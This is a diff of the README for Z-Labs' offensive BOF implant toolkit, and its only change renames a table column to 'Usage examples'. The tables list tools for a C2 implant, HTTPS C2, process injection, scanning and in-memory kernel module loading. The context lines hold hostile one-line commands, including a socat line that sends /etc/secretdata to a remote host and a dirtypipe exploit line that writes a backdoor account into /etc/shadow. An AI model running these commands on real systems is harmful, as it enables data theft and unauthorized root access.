@@ -11,7 +11,7 @@ BOFs developed and maintained by Z-Labs.
 
 ### Local Situational Awareness: SAL-BOF
 
-| BOF name  | Description | Supported platforms | Example
+| BOF name  | Description | Supported platforms | Usage examples
 | ------------- | ---------------------------------------------------- | --------------------------- | ------------------ |
 | [lskmod](bofs/src/lskmod.zig) | list currently loaded kernel modules | `Linux x86/x86_64/ARMv6+/AArch64` | `lskmod` |
 | [hostname](bofs/src/coreutils/hostname.zig) | show the system's host name | `Linux x86/x86_64/ARMv6+/AArch64` | `hostname` |
@@ -28,7 +28,7 @@ BOFs developed and maintained by Z-Labs.
 
 ### Filesystem interaction: FS-BOF
 
-| BOF name  | Description | Supported platforms | Example
+| BOF name  | Description | Supported platforms | Usage examples
 | ------------- | ---------------------------------------------------- | --------------------------- | ------------------ |
 | [pwd](bofs/src/pwd.zig) | print name of current/working directory | `Linux x86/x86_64/ARMv6+/AArch64`; `Windows x86/x86_64` | `pwd` |
 | [cd](bofs/src/cd.zig) | change working directory | `Linux x86/x86_64/ARMv6+/AArch64`; `Windows x86/x86_64` | `cd /` |
@@ -39,32 +39,32 @@ BOFs developed and maintained by Z-Labs.
 
 ### Networking: NET-BOF
 
-| BOF name  | Description | Supported platforms | Example
+| BOF name  | Description | Supported platforms | Usage examples
 | ------------- | ---------------------------------------------------- | --------------------------- | ------------------ |
 | [socat](bofs/socat/) | Arbitrary TCP and TLS connections | `Linux x86/x86_64/ARMv6+/AArch64` | `socat OPEN:/etc/secretdata TLS:remotehost:8443` |
 
 ### Remote Situational Awareness: SAR-BOF
 
-| BOF name  | Description | Supported platforms | Example
+| BOF name  | Description | Supported platforms | Usage examples
 | ------------- | ---------------------------------------------------- | --------------------------- | ------------------ |
 | [tcpScanner](bofs/src/tcpScanner.zig)  | TCP connect() port scanner  | `Linux x86/x86_64/ARMv6+/AArch64`; `Windows x86/x86_64` | `tcpScanner 4.3.2.1-255:22,80` |
 | [udpScanner](bofs/src/udpScanner.zig) | UDP port sweeper | `Linux x86/x86_64/ARMv6+/AArch64`; `Windows x86/x86_64` | `udpScanner 4.3.2.1-255:5000-5010` |
 
 ### Context elevation: Elevation-BOF
 
-| BOF name  | Description | Supported platforms | Example
+| BOF name  | Description | Supported platforms | Usage examples
 | ------------- | ---------------------------------------------------- | --------------------------- | ------------------ |
 | [dirtypipe](bofs/src/dirtypipe.zig) | Exploit for 'dirtypipe' vulnerability (CVE-2022-0847) implemented as a BOF | `Linux x86/x86_64/ARMv6+/AArch64` | `dirtypipe /etc/shadow 913 "backdoor:xxx:10123::::::"` 
 
 ### Process injection: Injection-BOF
 
-| BOF name  | Description | Supported platforms | Example
+| BOF name  | Description | Supported platforms | Usage examples
 | ------------- | ---------------------------------------------------- | --------------------------- | ------------------ |
 | [processInjectionSrdi](bofs/src/wProcessInjectionSrdi.zig) | This BOF can inject any other BOF to any running process | `Windows x86/x86_64` | `cli4bofs inject file:abs_path_to_bof -i:<pid>` |
 
 ### Text processing: TEXT-BOF
 
-| BOF name  | Description | Supported platforms | Example
+| BOF name  | Description | Supported platforms | Usage examples
 | ------------- | ---------------------------------------------------- | --------------------------- | ------------------ |
 | [grep](bofs/src/grep.zig) | Print lines that match patterns | `Linux x86/x86_64/ARMv6+/AArch64`; `Windows x86/x86_64` | `grep root /etc/passwd` |
 
@@ -74,19 +74,19 @@ BOFs developed and maintained by Z-Labs.
 
 ### Implant core: BOF0
 
-| BOF name  | Description | Supported platforms | Example
+| BOF name  | Description | Supported platforms | Usage examples
 | ------------- | ---------------------------------------------------- | --------------------------- | ------------------ |
 | [z-beac0n core](bofs/src/z-beac0n-core.zig) | Special purpose BOF so called `BOF zero`, it operates as standalone implant, manages other loaded BOFs; capable of executing other BOFs | `Linux x86/x86_64/ARMv6+/AArch64`; `Windows x86/x86_64` | `z-beac0n` |
 
 
 ### Implant C2 channel: C2-BOF
 
-| BOF name  | Description | Supported platforms | Example
+| BOF name  | Description | Supported platforms | Usage examples
 | ------------- | ---------------------------------------------------- | --------------------------- | ------------------ |
 | [C2channelHTTPS](bofs/src/C2channelHTTPS.zig) | Special purpose API-style BOF providing HTTPS C2 communication channel | `Linux x86/x86_64/ARMv6+/AArch64`; `Windows x86/x86_64` | `-` |
 
 ### Implant misc APIs: API-BOF
 
-| BOF name  | Description | Supported platforms | Example
+| BOF name  | Description | Supported platforms | Usage examples
 | ------------- | ---------------------------------------------------- | --------------------------- | ------------------ |
 | [kmodLoader](bofs/src/kmodLoader.zig) | API-style BOF; load/unload kernel module directly from memory (root privileges required) | `Linux x86/x86_64/ARMv6+/AArch64` | see docs |
